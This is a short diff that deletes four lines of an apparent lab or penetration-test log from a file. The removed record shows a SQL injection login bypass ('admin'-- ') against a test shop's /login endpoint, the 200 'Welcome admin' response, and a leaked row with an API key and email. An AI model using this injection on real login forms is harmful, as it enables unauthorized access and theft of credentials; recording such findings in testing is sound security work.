@@ -1,4 +1,0 @@
-{"request": "POST /login", "username": "admin'-- ", "response_status": 200,
- "response_body": "Welcome admin (admin)",
- "leaked_row": {"user": "admin", "api_key": "sk_live_7f3a9c1e5b", "email": "admin@shopx.test"},
- "tester": "lab-tester", "timestamp": "2026-12-10T11:02:44+05:30"}
